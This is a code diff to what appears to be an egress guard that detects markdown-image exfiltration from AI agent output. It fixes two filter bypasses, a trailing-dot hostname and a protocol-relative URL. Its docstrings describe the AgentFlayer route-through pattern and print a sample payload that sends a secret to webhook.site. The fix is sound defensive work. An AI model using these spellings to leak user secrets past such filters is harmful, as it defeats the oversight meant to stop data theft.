@@ -157,6 +157,12 @@ _BARE_URL = re.compile(r"(?<![\(\"'=])\bhttps?://[^\s\)\]\"'<>]+")
 
 _SCHEME_ALLOWED = ("http://", "https://")
 
+# A *protocol-relative* (scheme-relative, RFC 3986 "network-path") reference: the
+# authority is present, only the scheme is left for the renderer to supply. ``//host/p``
+# in a page served over https fetches ``https://host/p``, so it is a network URL in
+# every way that matters here — see _as_network_url.
+_PROTOCOL_RELATIVE = re.compile(r"^//[^/\\?#]")
+
 
 _KEBAB_SLUG = re.compile(r"^[a-z0-9]+([-_][a-z0-9]+)+$")
 
@@ -197,6 +203,92 @@ def _is_human_slug(seg: str, max_entropy: float) -> bool:
     if not _KEBAB_SLUG.match(seg):
         return False
     return _shannon(seg) < max_entropy
+
+
+def _normalize_host(raw_host: Optional[str]) -> str:
+    """Reduce a parsed hostname to the form the reputation lists are written in.
+
+    ``urlparse`` returns the host exactly as it appeared, and every host check in this
+    module is a string comparison against a list written in plain lowercase, no trailing
+    dot. So any DNS-equivalent spelling that is not *byte*-equal silently misses.
+
+    The one that matters is the **root-label dot**. ``webhook.site.`` is a fully
+    qualified domain name: DNS resolves it to the same address as ``webhook.site``, every
+    HTTP client fetches it, and the exfil beacon receives the request — but
+    ``"webhook.site." == "webhook.site"`` is False, and ``.endswith(".webhook.site")`` is
+    also False. One character took all 25 entries of ``_EXFIL_BEACON_HOSTS`` from a hard
+    block down to the generic "external image" score, which does not block.
+
+    That is the inverse of the guard's stated rule (module docstring: beacon hosts are
+    "hard block, never safe because well-known"), and it is the AgentFlayer route-through
+    shape — reach the same collector by a spelling the filter does not recognize.
+
+    Normalizing once, here, is what keeps the three consumers of this value in agreement:
+    ``_is_beacon``, ``_is_allowed`` and ``_is_public_code_forge_artifact`` all match on
+    the same string. Fixing only ``_is_beacon`` would leave the allowlist and the
+    code-forge exemption reading a different host than the block list.
+
+    Note the asymmetry this closes: on the beacon list a trailing dot *weakened* the
+    verdict (bypass); on ``allowed_domains`` it *strengthened* it, since an operator's own
+    ``https://mycdn.com./logo.png`` fell off the allowlist and got flagged. Both are the
+    same missing normalization, and both are fixed by it.
+    """
+    h = (raw_host or "").lower()
+    # A single trailing dot is the DNS root label; repeated dots are not a valid name,
+    # so strip the root label only and leave anything malformed to fail the match.
+    if h.endswith(".") and not h.endswith(".."):
+        h = h[:-1]
+    return h
+
+
+def _as_network_url(url: str) -> Optional[str]:
+    """Return ``url`` in a form ``urlparse`` yields an authority for, or None if it is
+    not a network reference at all.
+
+    ``_classify`` gated on ``url.lower().startswith(("http://", "https://"))``, so every
+    host check downstream — beacon list, allowlist, code-forge exemption — only ever ran
+    on a URL that spelled its scheme out. A **protocol-relative** reference does not::
+
+        ![x](//webhook.site/log?d=<secret>)
+
+    RFC 3986 calls that a network-path reference: the authority is fully present and the
+    scheme is inherited from the embedding document. Rendered in any page served over
+    https — a GitHub comment, a hosted chat transcript, a docs site — it fetches
+    ``https://webhook.site/log?d=<secret>`` and the beacon receives the request. Markdown
+    and HTML renderers resolve it; browsers have since HTML 4. It is the same zero-click
+    auto-fetch the module exists to stop.
+
+    The guard did not score it at all. Measured on the unfixed guard, a known secret in a
+    markdown image at ``webhook.site`` scores **0.97 / blocked**, and the byte-identical
+    URL written ``//webhook.site/...`` scores **0.0 / clean** — and ``sanitize()`` hands
+    the channel back untouched, which is worse than the miss: a caller that sanitizes
+    before publishing is told the text is now safe.
+
+    This is the same shape as the trailing-dot bypass ``_normalize_host`` closes: reach
+    the same collector by a spelling the filter does not recognize, which the module
+    docstring names as the AgentFlayer route-through pattern. Both are a host check that
+    never saw the host.
+
+    Normalizing here, before ``urlparse``, is what keeps the fix in one place. The three
+    extractors already *capture* these URLs (``_MD_IMAGE``, ``_HTML_IMG``, ``_MD_LINK``
+    all match ``(//host/path)``), so nothing upstream needs to change and the finding
+    still reports the author's original spelling — ``_UrlFinding.url`` stays the captured
+    text, so ``sanitize()``'s offending-set lookup matches and the neutralizers fire.
+
+    What stays ignored: a plain relative path (``/logo.png``, ``img/x.png``) has no
+    authority, so it cannot name an external host and is not a channel. ``//`` followed by
+    another slash, a query or a fragment is not an authority either. Non-http(s) schemes
+    (``mailto:``, ``ftp:``) are unchanged — out of scope, as before.
+    """
+    low = url.lower()
+    if low.startswith(_SCHEME_ALLOWED):
+        return url
+    if _PROTOCOL_RELATIVE.match(url):
+        # Borrow a scheme purely so urlparse exposes the authority. Which of http/https
+        # the renderer actually supplies does not change any check below: every one of
+        # them reads the host, the path or the query, never the scheme.
+        return "https:" + url
+    return None
 
 
 def _clean_url(raw: str) -> str:
@@ -357,12 +449,12 @@ class EgressChannelGuard:
         if not url or url.startswith("data:") or url.startswith("#"):
             return None
         # Only http(s) is an exfil channel here; mailto/relative/etc. are ignored.
-        low = url.lower()
-        if not low.startswith(_SCHEME_ALLOWED):
+        scan_url = _as_network_url(url)
+        if scan_url is None:
             return None
 
-        parsed = urllib.parse.urlparse(url)
-        host = (parsed.hostname or "").lower()
+        parsed = urllib.parse.urlparse(scan_url)
+        host = _normalize_host(parsed.hostname)
         query = parsed.query or ""
         path = parsed.path or ""
 
